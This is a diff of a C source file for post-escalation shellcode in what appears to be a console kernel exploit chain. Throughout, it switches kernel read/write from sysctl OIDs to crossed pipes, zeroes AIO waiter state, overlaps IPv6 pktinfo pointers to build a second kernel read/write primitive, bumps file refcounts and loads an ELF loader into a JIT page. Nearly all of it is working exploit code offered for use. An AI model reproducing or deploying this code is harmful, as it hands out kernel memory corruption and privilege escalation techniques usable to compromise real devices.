@@ -1,9 +1,9 @@
 /*
- * post_esc_nkexp.c — Post-escalation shellcode: direct elfldr load, no kexp.
+ * post_esc_nkexp.c — Post-escalation shellcode: pipe R/W, no sysctl.
  *
- * Runs after relapse grants sysctl-based kernel R/W. Creates crossed pipes,
- * cleans up AIO state, parses elfldr.elf into a pre-created JIT page, sets
- * up IPv6 socket R/W for elfldr, and calls elfldr's entry directly.
+ * Receives already-crossed pipes from ROP stages. Uses pipe-based kernel
+ * R/W for all kernel access (like wobkot). Sysctl OIDs are restored
+ * before this shellcode runs.
  *
  * Build (must use -O1, NOT -O2 — GCC -O2 miscompiles setsockopt buffer ptrs):
  *   gcc -nostdlib -fPIC -fno-stack-protector -fcf-protection=none -O1 \
@@ -12,33 +12,33 @@
  *   objcopy -O binary -j .text post_esc_nkexp_flat.o post_esc_nkexp.bin
  *
  * Args layout (byte offsets from args pointer):
- *   +0x00: fn_sysctl           +0x08: fn_pipe2
- *   +0x10: fn_close            +0x18: fn_aio_cancel
- *   +0x20: mw[4]               +0x30: mr[4]              +0x40: mo[4]
- *   +0x50: wl, rl, ol          +0x60: fdp
- *   +0x68: fproc               +0x70: aio_off, w_off
- *   +0x78: okind               +0x80: oid save data (72B)
- *   +0xC8: nids, nfds          +0xD0: fn_memcpy
- *   +0xD8: elfldr_staging      +0xE0: elfldr_size (u32)
- *   +0xE8: fn_jitshm_create    +0xF0: fn_mmap
- *   +0xF8: kernel_data_base    +0x100: fn_dlsym
- *   +0x108: ucred_addr         +0x110: orig_ucred[13] (52B + 4B pad → 0x148)
- *   +0x148: fn_lk_socket       +0x150: fn_lk_setsockopt
- *   +0x158: fn_pthread_create  +0x160: fn_pthread_join
- *   +0x168: data[] — cleanup_ids[nids], cleanup_fds[nfds], then output
+ *   +0x00: fn_read             +0x08: fn_write
+ *   +0x10: fn_pipe2            +0x18: fn_aio_cancel
+ *   +0x20: fn_close            +0x28: fn_memcpy
+ *   +0x30: fn_socket           +0x38: fn_setsockopt
+ *   +0x40: fn_jitshm_create    +0x48: fn_mmap
+ *   +0x50: fn_pthread_create   +0x58: fn_pthread_join
+ *   +0x60: fn_dlsym (void*)    +0x68: kernel_data_base
+ *   +0x70: master_rd (i32)     +0x74: master_wr (i32)
+ *   +0x78: victim_rd (i32)     +0x7C: victim_wr (i32)
+ *   +0x80: fd_ptr (u64)        +0x88: fproc (u64)
+ *   +0x90: aio_off (u32)       +0x94: w_off (u32)
+ *   +0x98: elfldr_staging (u64) +0xA0: elfldr_size (u32)
+ *   +0xA8: fn_ioctl            +0xB0: nids (u32)  +0xB4: nfds (u32)
+ *   +0xB8: data[] — cleanup_ids[nids], cleanup_fds[nfds], then output
  *
  * Output (at end of data[]):
- *   +0x00: master_pipe[0..1]   +0x08: victim_pipe[0..1]
- *   +0x10: m_fdata (u64)       +0x18: v_fdata (u64)
- *   +0x20: zeroed (i32)        +0x24: aio_cancel_rv (i32)
- *   +0x28: fds_closed (i32)    +0x2C: elfldr_rv (i32)
- *   +0x30: status (i32)        +0x34: payloadout (i32)
+ *   +0x00: zeroed (i32)     +0x04: aio_cancel_rv (i32)
+ *   +0x08: fds_closed (i32) +0x0C: elfldr_rv (i32)
+ *   +0x10: status (i32)     +0x14: thread_handle_lo (i32)
+ *   +0x18: diag: pktinfo_readback (u64)
+ *   +0x20: diag: pktinfo_expected (u64)
  */
 #include <stdint.h>
 #include <stddef.h>
 
-typedef int (*sysctl_fn_t)(const int *, unsigned int, void *, size_t *,
-                            const void *, size_t);
+typedef int64_t (*read_fn_t)(int, void *, uint64_t);
+typedef int64_t (*write_fn_t)(int, const void *, uint64_t);
 typedef int (*pipe2_fn_t)(int *, int);
 typedef int (*close_fn_t)(int);
 typedef int (*aio_fn_t)(uint32_t *, int, uint32_t *);
@@ -47,7 +47,7 @@ typedef int (*socket_fn_t)(int, int, int);
 typedef int (*setsockopt_fn_t)(int, int, int, const void *, int);
 typedef int (*jitshm_fn_t)(const char *, uint64_t, int);
 typedef void *(*mmap_fn_t)(void *, uint64_t, int, int, int, uint64_t);
-typedef int (*pthread_create_fn_t)(uint64_t *, void *, void *, void *);
+typedef int (*pthread_create_fn_t)(uint64_t *, void *, void *, void *, const char *);
 typedef int (*pthread_join_fn_t)(uint64_t, void **);
 
 #define FDS 0x30
@@ -69,50 +69,90 @@ typedef struct {
     int *payloadout;
 } elfldr_args_t;
 
-/* ── Sysctl-based kernel R/W ── */
 
-static void sethi(sysctl_fn_t fn, const int *mo, unsigned ol,
-                  uint32_t h, uint32_t *chi) {
-    if (h == *chi) return;
-    uint32_t v = h;
-    fn(mo, ol, 0, 0, &v, 4);
-    *chi = h;
-}
+/* ── Pipe-based kernel R/W ── */
 
-static uint32_t kr32(sysctl_fn_t fn, const int *mw, unsigned wl,
-                     const int *mr, unsigned rl, uint32_t lo) {
-    uint32_t v = lo;
-    fn(mw, wl, 0, 0, &v, 4);
+typedef struct {
+    uint32_t cnt;
+    uint32_t in;
     uint32_t out;
-    size_t len = 4;
-    fn(mr, rl, &out, &len, 0, 0);
-    return out;
+    uint32_t size;
+    uint64_t buffer;
+} pipebuf_t;
+
+static int flush_pipe(read_fn_t rfn, write_fn_t wfn,
+                      int mrd, int mwr, pipebuf_t *c) {
+    if (wfn(mwr, c, sizeof(*c)) != sizeof(*c)) return -1;
+    if (rfn(mrd, c, sizeof(*c)) != sizeof(*c)) return -1;
+    return 0;
 }
 
-static uint64_t kr64(sysctl_fn_t fn, const int *mw, unsigned wl,
-                     const int *mr, unsigned rl, const int *mo, unsigned ol,
-                     uint64_t addr, uint32_t *chi) {
-    sethi(fn, mo, ol, (uint32_t)(addr >> 32), chi);
-    uint32_t lo = kr32(fn, mw, wl, mr, rl, (uint32_t)addr);
-    uint32_t hi = kr32(fn, mw, wl, mr, rl, (uint32_t)(addr + 4));
-    return (uint64_t)lo | ((uint64_t)hi << 32);
+static uint64_t pkr64(read_fn_t rfn, write_fn_t wfn,
+                      int mrd, int mwr, int vrd, uint64_t addr) {
+    pipebuf_t c = {8, 0, 0, PAGE_SIZE, addr};
+    uint64_t val = 0;
+    if (flush_pipe(rfn, wfn, mrd, mwr, &c)) return 0;
+    rfn(vrd, &val, 8);
+    return val;
 }
 
-static void kw32(sysctl_fn_t fn, const int *mw, unsigned wl,
-                 const int *mr, unsigned rl, const int *mo, unsigned ol,
-                 uint64_t addr, uint32_t value, uint32_t *chi) {
-    sethi(fn, mo, ol, (uint32_t)(addr >> 32), chi);
-    uint32_t lo = (uint32_t)addr;
-    fn(mw, wl, 0, 0, &lo, 4);
-    fn(mr, rl, 0, 0, &value, 4);
+static uint32_t pkr32(read_fn_t rfn, write_fn_t wfn,
+                      int mrd, int mwr, int vrd, uint64_t addr) {
+    pipebuf_t c = {4, 0, 0, PAGE_SIZE, addr};
+    uint32_t val = 0;
+    if (flush_pipe(rfn, wfn, mrd, mwr, &c)) return 0;
+    rfn(vrd, &val, 4);
+    return val;
 }
 
-static void kw64(sysctl_fn_t fn, const int *mw, unsigned wl,
-                 const int *mr, unsigned rl, const int *mo, unsigned ol,
-                 uint64_t addr, uint64_t value, uint32_t *chi) {
-    kw32(fn, mw, wl, mr, rl, mo, ol, addr, (uint32_t)value, chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, addr + 4, (uint32_t)(value >> 32), chi);
+static void pkw32(read_fn_t rfn, write_fn_t wfn,
+                  int mrd, int mwr, int vwr,
+                  uint64_t addr, uint32_t val) {
+    pipebuf_t c = {4, 0, 0, PAGE_SIZE, addr};
+    if (flush_pipe(rfn, wfn, mrd, mwr, &c)) return;
+    wfn(vwr, &val, 4);
 }
+
+
+/* ── Pipe-based kw32 batch + verify read ──
+ * Standalone entry point for OID restore from ROP stages.
+ * Args: +0x00 fn_read, +0x08 fn_write,
+ *       +0x10 mrd, +0x14 mwr, +0x18 vrd, +0x1C vwr,
+ *       +0x20 verify_addr (u64)
+ *       +0x28 count (u32)
+ *       +0x30 pairs[count]: { addr (u64), value (u32), pad (u32) } x count
+ * Output at +0x30 + count*16:
+ *       +0x00 verify_val (u64), +0x08 written (i32), +0x0C status (i32) */
+int pipe_kw32_batch(void *arg) {
+    uint8_t *a = (uint8_t *)arg;
+    read_fn_t rfn   = *(read_fn_t *)(a + 0x00);
+    write_fn_t wfn  = *(write_fn_t *)(a + 0x08);
+    int mrd = *(int32_t *)(a + 0x10);
+    int mwr = *(int32_t *)(a + 0x14);
+    int vrd = *(int32_t *)(a + 0x18);
+    int vwr = *(int32_t *)(a + 0x1C);
+    uint64_t verify_addr = *(uint64_t *)(a + 0x20);
+    uint32_t count  = *(uint32_t *)(a + 0x28);
+
+    uint8_t *pairs = a + 0x30;
+    uint8_t *out   = pairs + count * 16;
+    *(int32_t *)(out + 0x0C) = -1;
+
+    int written = 0;
+    for (uint32_t i = 0; i < count; i++) {
+        uint64_t addr = *(uint64_t *)(pairs + i * 16);
+        uint32_t val  = *(uint32_t *)(pairs + i * 16 + 8);
+        pkw32(rfn, wfn, mrd, mwr, vwr, addr, val);
+        written++;
+    }
+    *(int32_t *)(out + 0x08) = written;
+
+    uint64_t vval = pkr64(rfn, wfn, mrd, mwr, vrd, verify_addr);
+    *(uint64_t *)(out + 0x00) = vval;
+    *(int32_t *)(out + 0x0C) = 0;
+    return 0;
+}
+
 
 /* ── ELF loader ── */
 
@@ -168,113 +208,65 @@ static uintptr_t load_elfldr_elf(
     return jit_base;
 }
 
+
 /* ── Main entry ── */
 
 int mega3(void *args) {
     uint8_t *a = (uint8_t *)args;
 
-    sysctl_fn_t fn  = *(sysctl_fn_t *)(a + 0x00);
-    pipe2_fn_t  p2  = *(pipe2_fn_t *)(a + 0x08);
-    close_fn_t  cl  = *(close_fn_t *)(a + 0x10);
-    aio_fn_t    ac  = *(aio_fn_t *)(a + 0x18);
-    int *mw = (int *)(a + 0x20), *mr = (int *)(a + 0x30), *mo = (int *)(a + 0x40);
-    unsigned wl = *(uint32_t *)(a + 0x50);
-    unsigned rl = *(uint32_t *)(a + 0x54);
-    unsigned ol = *(uint32_t *)(a + 0x58);
-    uint64_t fdp   = *(uint64_t *)(a + 0x60);
-    uint64_t fproc = *(uint64_t *)(a + 0x68);
-    uint32_t aio_off = *(uint32_t *)(a + 0x70);
-    uint32_t w_off   = *(uint32_t *)(a + 0x74);
-    uint32_t okind   = *(uint32_t *)(a + 0x78);
-    uint32_t nids    = *(uint32_t *)(a + 0xC8);
-    uint32_t nfds    = *(uint32_t *)(a + 0xCC);
-
-    memcpy_fn_t     mcpy            = *(memcpy_fn_t *)(a + 0xD0);
-    uint8_t        *elfldr_staging  = (uint8_t *)*(uint64_t *)(a + 0xD8);
-    uint32_t        elfldr_size     = *(uint32_t *)(a + 0xE0);
-    jitshm_fn_t     jitshm_create   = *(jitshm_fn_t *)(a + 0xE8);
-    mmap_fn_t       mmap_fn         = *(mmap_fn_t *)(a + 0xF0);
-    uint64_t        kernel_data_base = *(uint64_t *)(a + 0xF8);
-    void           *fn_dlsym        = *(void **)(a + 0x100);
-    socket_fn_t     lk_socket       = *(socket_fn_t *)(a + 0x148);
-    setsockopt_fn_t lk_setsockopt   = *(setsockopt_fn_t *)(a + 0x150);
-    pthread_create_fn_t pt_create   = *(pthread_create_fn_t *)(a + 0x158);
-    pthread_join_fn_t   pt_join     = *(pthread_join_fn_t *)(a + 0x160);
-    uint64_t        ucred_addr      = *(uint64_t *)(a + 0x108);
-    uint32_t       *orig_ucred      = (uint32_t *)(a + 0x110);
-
-    uint32_t *ids     = (uint32_t *)(a + 0x168);
+    read_fn_t  rfn = *(read_fn_t *)(a + 0x00);
+    write_fn_t wfn = *(write_fn_t *)(a + 0x08);
+    aio_fn_t   ac  = *(aio_fn_t *)(a + 0x18);
+    close_fn_t cl  = *(close_fn_t *)(a + 0x20);
+    int mrd = *(int32_t *)(a + 0x70);
+    int mwr = *(int32_t *)(a + 0x74);
+    int vrd = *(int32_t *)(a + 0x78);
+    int vwr = *(int32_t *)(a + 0x7C);
+    uint64_t fproc   = *(uint64_t *)(a + 0x88);
+    uint32_t aio_off = *(uint32_t *)(a + 0x90);
+    uint32_t w_off   = *(uint32_t *)(a + 0x94);
+    uint32_t nids = *(uint32_t *)(a + 0xB0);
+    uint32_t nfds = *(uint32_t *)(a + 0xB4);
+    uint32_t *ids     = (uint32_t *)(a + 0xB8);
     uint32_t *fds_arr = ids + nids;
     uint8_t  *out     = (uint8_t *)(fds_arr + nfds);
 
-    uint32_t chi = 0xFFFFFFFF;
-    *(int32_t *)(out + 0x30) = -1;
+    *(int32_t *)(out + 0x10) = -1;
 
-    /* ── Create + cross pipes ── */
-    int mp[2], vp[2];
-    if (p2(mp, 0) != 0) return -1;
-    if (p2(vp, 0) != 0) return -2;
-    *(int32_t *)(out + 0x00) = mp[0];
-    *(int32_t *)(out + 0x04) = mp[1];
-    *(int32_t *)(out + 0x08) = vp[0];
-    *(int32_t *)(out + 0x0C) = vp[1];
-
-    uint64_t fdt    = kr64(fn, mw, wl, mr, rl, mo, ol, fdp, &chi);
-    uint64_t ofiles = fdt + 8;
-    uint64_t mfp = kr64(fn, mw, wl, mr, rl, mo, ol, ofiles + mp[0] * FDS, &chi);
-    uint64_t mfd = kr64(fn, mw, wl, mr, rl, mo, ol, mfp, &chi);
-    uint64_t vfp = kr64(fn, mw, wl, mr, rl, mo, ol, ofiles + vp[0] * FDS, &chi);
-    uint64_t vfd = kr64(fn, mw, wl, mr, rl, mo, ol, vfp, &chi);
-    *(uint64_t *)(out + 0x10) = mfd;
-    *(uint64_t *)(out + 0x18) = vfd;
-    kw32(fn, mw, wl, mr, rl, mo, ol, mfd + 0x10, (uint32_t)vfd, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, mfd + 0x14, (uint32_t)(vfd >> 32), &chi);
-
-    int pf[4] = { mp[0], mp[1], vp[0], vp[1] };
-    for (int i = 0; i < 4; i++) {
-        uint64_t fp = kr64(fn, mw, wl, mr, rl, mo, ol, ofiles + pf[i] * FDS, &chi);
-        sethi(fn, mo, ol, (uint32_t)((fp + 0x28) >> 32), &chi);
-        uint32_t cnt = kr32(fn, mw, wl, mr, rl, (uint32_t)(fp + 0x28));
-        kw32(fn, mw, wl, mr, rl, mo, ol, fp + 0x28, cnt + 1, &chi);
-    }
-
-    /* ── AIO waiter cleanup ── */
-    uint64_t at = kr64(fn, mw, wl, mr, rl, mo, ol, fproc + aio_off, &chi);
+    /* ── AIO waiter cleanup (pipe R/W) ── */
+    uint64_t at = pkr64(rfn, wfn, mrd, mwr, vrd, fproc + aio_off);
     int zeroed = 0;
     for (uint32_t i = 0; i < nids; i++) {
         uint32_t aid = ids[i];
-        uint64_t bk = kr64(fn, mw, wl, mr, rl, mo, ol,
-                           at + (aid % 0x2000) / 0x80 * 8, &chi);
+        uint64_t bk = pkr64(rfn, wfn, mrd, mwr, vrd,
+                            at + (aid % 0x2000) / 0x80 * 8);
         if (!bk) continue;
-        uint64_t en = kr64(fn, mw, wl, mr, rl, mo, ol,
-                           bk + (aid % 0x80) * 0x30 + 0x10, &chi);
+        uint64_t en = pkr64(rfn, wfn, mrd, mwr, vrd,
+                            bk + (aid % 0x80) * 0x30 + 0x10);
         if (!en) continue;
-        uint64_t ba = kr64(fn, mw, wl, mr, rl, mo, ol, en + 0x10, &chi);
+        uint64_t ba = pkr64(rfn, wfn, mrd, mwr, vrd, en + 0x10);
         if (!ba) continue;
-        uint64_t w = kr64(fn, mw, wl, mr, rl, mo, ol, ba + w_off, &chi);
+        uint64_t w = pkr64(rfn, wfn, mrd, mwr, vrd, ba + w_off);
         if (w) {
-            kw32(fn, mw, wl, mr, rl, mo, ol, ba + w_off, 0, &chi);
-            kw32(fn, mw, wl, mr, rl, mo, ol, ba + w_off + 4, 0, &chi);
+            pkw32(rfn, wfn, mrd, mwr, vwr, ba + w_off, 0);
+            pkw32(rfn, wfn, mrd, mwr, vwr, ba + w_off + 4, 0);
             zeroed++;
         }
     }
-    *(int32_t *)(out + 0x20) = zeroed;
-    *(int32_t *)(out + 0x24) = ac(ids, nids, ids);
+    *(int32_t *)(out + 0x00) = zeroed;
+    *(int32_t *)(out + 0x04) = ac(ids, nids, ids);
     int closed = 0;
     for (uint32_t i = 0; i < nfds; i++) { cl(fds_arr[i]); closed++; }
-    *(int32_t *)(out + 0x28) = closed;
-
-    /* ── Create JIT page + load elfldr ELF ── */
-    uint64_t entry_addr = 0;
-    if (!load_elfldr_elf(elfldr_staging, elfldr_size,
-                         jitshm_create, mmap_fn, mcpy, &entry_addr))
-        { *(int32_t *)(out + 0x30) = -10; return -10; }
+    *(int32_t *)(out + 0x08) = closed;
 
     /* ── IPv6 socket R/W pair for elfldr ── */
+    socket_fn_t     lk_socket     = *(socket_fn_t *)(a + 0x30);
+    setsockopt_fn_t lk_setsockopt = *(setsockopt_fn_t *)(a + 0x38);
+    pipe2_fn_t      p2            = *(pipe2_fn_t *)(a + 0x10);
     int rwpair[2], rwpipe[2];
 
     rwpair[0] = lk_socket(AF_INET6, SOCK_DGRAM, 0);
-    if (rwpair[0] < 0) { *(int32_t *)(out + 0x30) = -20; return -20; }
+    if (rwpair[0] < 0) { *(int32_t *)(out + 0x10) = -20; return -20; }
 
     volatile uint8_t cmsg[24];
     for (int i = 0; i < 24; i++) cmsg[i] = 0;
@@ -282,47 +274,82 @@ int mega3(void *args) {
     void *cmsg_p;
     __asm__ volatile("lea %1, %0" : "=r"(cmsg_p) : "m"(cmsg));
     int sr = lk_setsockopt(rwpair[0], IPPROTO_IPV6, IPV6_2292PKTOPTIONS, cmsg_p, 24);
-    if (sr != 0) { *(int32_t *)(out + 0x2C) = sr; *(int32_t *)(out + 0x30) = -22; return -22; }
+    if (sr != 0) { *(int32_t *)(out + 0x0C) = sr; *(int32_t *)(out + 0x10) = -22; return -22; }
 
     rwpair[1] = lk_socket(AF_INET6, SOCK_DGRAM, 0);
-    if (rwpair[1] < 0) { *(int32_t *)(out + 0x30) = -21; return -21; }
+    if (rwpair[1] < 0) { *(int32_t *)(out + 0x10) = -21; return -21; }
 
     volatile uint8_t pktinfo[20];
     for (int i = 0; i < 20; i++) pktinfo[i] = 0;
     void *pktinfo_p;
     __asm__ volatile("lea %1, %0" : "=r"(pktinfo_p) : "m"(pktinfo));
     sr = lk_setsockopt(rwpair[1], IPPROTO_IPV6, IPV6_PKTINFO, pktinfo_p, 20);
-    if (sr != 0) { *(int32_t *)(out + 0x2C) = sr; *(int32_t *)(out + 0x30) = -23; return -23; }
+    if (sr != 0) { *(int32_t *)(out + 0x0C) = sr; *(int32_t *)(out + 0x10) = -23; return -23; }
 
-    if (p2(rwpipe, 0) != 0) { *(int32_t *)(out + 0x30) = -24; return -24; }
+    if (p2(rwpipe, 0) != 0) { *(int32_t *)(out + 0x10) = -24; return -24; }
 
+    /* Re-derive ofiles from fd_ptr via pipe R/W. The fd table may have
+     * been reallocated after the AIO fd close above. */
+    uint64_t fd_ptr = *(uint64_t *)(a + 0x80);
+    uint64_t fdt = pkr64(rfn, wfn, mrd, mwr, vrd, fd_ptr);
+    uint64_t ofiles = fdt + 8;
+
+    /* ── fhold rwpair sockets (pipe R/W) ── */
     for (int i = 0; i < 2; i++) {
-        uint64_t fp = kr64(fn, mw, wl, mr, rl, mo, ol,
-                           ofiles + rwpair[i] * FDS, &chi);
-        sethi(fn, mo, ol, (uint32_t)((fp + 0x28) >> 32), &chi);
-        uint32_t cnt = kr32(fn, mw, wl, mr, rl, (uint32_t)(fp + 0x28));
-        kw32(fn, mw, wl, mr, rl, mo, ol, fp + 0x28, cnt + 1, &chi);
+        uint64_t fp = pkr64(rfn, wfn, mrd, mwr, vrd,
+                            ofiles + rwpair[i] * FDS);
+        uint32_t cnt = pkr32(rfn, wfn, mrd, mwr, vrd, fp + 0x28);
+        pkw32(rfn, wfn, mrd, mwr, vwr, fp + 0x28, cnt + 1);
     }
 
-    /* ── Overlap pktinfo pointers ── */
+    /* ── Overlap pktinfo pointers (pipe R/W) ── */
     uint64_t master_opts, victim_opts;
     for (int i = 0; i < 2; i++) {
-        uint64_t fp   = kr64(fn, mw, wl, mr, rl, mo, ol, ofiles + rwpair[i] * FDS, &chi);
-        uint64_t so   = kr64(fn, mw, wl, mr, rl, mo, ol, fp, &chi);
-        uint64_t pcb  = kr64(fn, mw, wl, mr, rl, mo, ol, so + 0x18, &chi);
-        uint64_t opts = kr64(fn, mw, wl, mr, rl, mo, ol, pcb + 0x120, &chi);
+        uint64_t fp   = pkr64(rfn, wfn, mrd, mwr, vrd, ofiles + rwpair[i] * FDS);
+        uint64_t so   = pkr64(rfn, wfn, mrd, mwr, vrd, fp);
+        uint64_t pcb  = pkr64(rfn, wfn, mrd, mwr, vrd, so + 0x18);
+        uint64_t opts = pkr64(rfn, wfn, mrd, mwr, vrd, pcb + 0x120);
         if (i == 0) master_opts = opts; else victim_opts = opts;
     }
-    kw64(fn, mw, wl, mr, rl, mo, ol, master_opts + 0x10, victim_opts + 0x10, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, master_opts + 0xC0, 0x13370000, &chi);
+    pkw32(rfn, wfn, mrd, mwr, vwr, master_opts + 0x10, (uint32_t)(victim_opts + 0x10));
+    pkw32(rfn, wfn, mrd, mwr, vwr, master_opts + 0x14, (uint32_t)((victim_opts + 0x10) >> 32));
+    pkw32(rfn, wfn, mrd, mwr, vwr, master_opts + 0xC0, 0x13370000);
 
-    uint64_t rpipe_fp = kr64(fn, mw, wl, mr, rl, mo, ol, ofiles + rwpipe[0] * FDS, &chi);
-    uint64_t rpipe_f_data = kr64(fn, mw, wl, mr, rl, mo, ol, rpipe_fp, &chi);
+    /* Verify pktinfo overlap */
+    uint64_t check_pkt = pkr64(rfn, wfn, mrd, mwr, vrd, master_opts + 0x10);
+    uint32_t check_magic = pkr32(rfn, wfn, mrd, mwr, vrd, master_opts + 0xC0);
+    *(uint64_t *)(out + 0x18) = check_pkt;
+    *(uint64_t *)(out + 0x20) = victim_opts + 0x10;
+    if (check_pkt != victim_opts + 0x10) {
+        *(int32_t *)(out + 0x10) = -50;
+        return -50;
+    }
+    if (check_magic != 0x13370000) {
+        *(int32_t *)(out + 0x10) = -51;
+        return -51;
+    }
 
-    /* ── Spawn elfldr on its own thread ──
-     * elfldr re-escalates itself via elfldr_raise_privileges() using
-     * IPv6 socket R/W. Meanwhile we restore ucred + OIDs on this thread
-     * while elfldr is starting up, then join. */
+    uint64_t rpipe_fp = pkr64(rfn, wfn, mrd, mwr, vrd, ofiles + rwpipe[0] * FDS);
+    uint64_t rpipe_f_data = pkr64(rfn, wfn, mrd, mwr, vrd, rpipe_fp);
+
+    /* ── JIT + load elfldr ELF ── */
+    memcpy_fn_t     mcpy          = *(memcpy_fn_t *)(a + 0x28);
+    jitshm_fn_t     jitshm_create = *(jitshm_fn_t *)(a + 0x40);
+    mmap_fn_t       mmap_fn       = *(mmap_fn_t *)(a + 0x48);
+    uint8_t        *elfldr_staging = (uint8_t *)*(uint64_t *)(a + 0x98);
+    uint32_t        elfldr_size   = *(uint32_t *)(a + 0xA0);
+
+    uint64_t entry_addr = 0;
+    if (!load_elfldr_elf(elfldr_staging, elfldr_size,
+                         jitshm_create, mmap_fn, mcpy, &entry_addr))
+        { *(int32_t *)(out + 0x10) = -10; return -10; }
+
+    /* ── Spawn elfldr + join ── */
+    pthread_create_fn_t pt_create = *(pthread_create_fn_t *)(a + 0x50);
+    pthread_join_fn_t   pt_join   = *(pthread_join_fn_t *)(a + 0x58);
+    void           *fn_dlsym      = *(void **)(a + 0x60);
+    uint64_t        kernel_data_base = *(uint64_t *)(a + 0x68);
+
     int payloadout = 0;
     elfldr_args_t elfldr_args = {
         .dlsym = fn_dlsym,
@@ -333,53 +360,14 @@ int mega3(void *args) {
         .payloadout = &payloadout,
     };
     uint64_t thread_handle = 0;
-    int pcr = pt_create(&thread_handle, 0, (void *)entry_addr, &elfldr_args);
-    if (pcr != 0) { *(int32_t *)(out + 0x2C) = pcr; *(int32_t *)(out + 0x30) = -30; return -30; }
+    int pcr = pt_create(&thread_handle, 0, (void *)entry_addr, &elfldr_args, 0);
+    if (pcr != 0) { *(int32_t *)(out + 0x0C) = pcr; *(int32_t *)(out + 0x10) = -30; return -30; }
 
-    /* ── Restore ucred while elfldr runs on its thread ── */
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x04, orig_ucred[0], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x08, orig_ucred[1], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x0C, orig_ucred[2], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x10, orig_ucred[3], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x14, orig_ucred[4], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x18, orig_ucred[5], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x68, orig_ucred[6], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x6C, orig_ucred[7], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x60, orig_ucred[8], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x64, orig_ucred[9], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x30, orig_ucred[10], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x34, orig_ucred[11], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x80, orig_ucred[12], &chi);
+    void *thread_rv = 0;
+    pt_join(thread_handle, &thread_rv);
+    *(int32_t *)(out + 0x0C) = (int32_t)(int64_t)thread_rv;
+    *(int32_t *)(out + 0x14) = (int32_t)(thread_handle & 0xFFFFFFFF);
 
-    /* ── OID restore (kills sysctl R/W) ── */
-    uint64_t ck = *(uint64_t *)(a + 0x80), ca = *(uint64_t *)(a + 0x88);
-    uint32_t *sc = (uint32_t *)(a + 0x90);
-    uint64_t bk2 = *(uint64_t *)(a + 0x98), ba2 = *(uint64_t *)(a + 0xA0);
-    uint32_t *sb = (uint32_t *)(a + 0xA8);
-    uint64_t ak = *(uint64_t *)(a + 0xB0), aa = *(uint64_t *)(a + 0xB8);
-    uint32_t *sa = (uint32_t *)(a + 0xC0);
-
-    sethi(fn, mo, ol, (uint32_t)(ck >> 32), &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ck, okind, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ca, sc[0], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ca + 4, sc[1], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ck - 0x1C + 0x58, 0, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ck - 0x1C + 0x5C, 0, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, bk2, okind, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ba2, sb[0], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ba2 + 4, sb[1], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, bk2 - 0x1C + 0x58, 0, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, bk2 - 0x1C + 0x5C, 0, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ak, okind, &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, aa, sa[0], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, aa + 4, sa[1], &chi);
-    kw32(fn, mw, wl, mr, rl, mo, ol, ak - 0x1C + 0x5C, 0, &chi);
-
-    /* ── Wait for elfldr thread ── */
-    pt_join(thread_handle, 0);
-    *(int32_t *)(out + 0x2C) = payloadout;
-    *(int32_t *)(out + 0x34) = (int32_t)(thread_handle & 0xFFFFFFFF);
-
-    *(int32_t *)(out + 0x30) = 0;
+    *(int32_t *)(out + 0x10) = 0;
     return 0;
 }
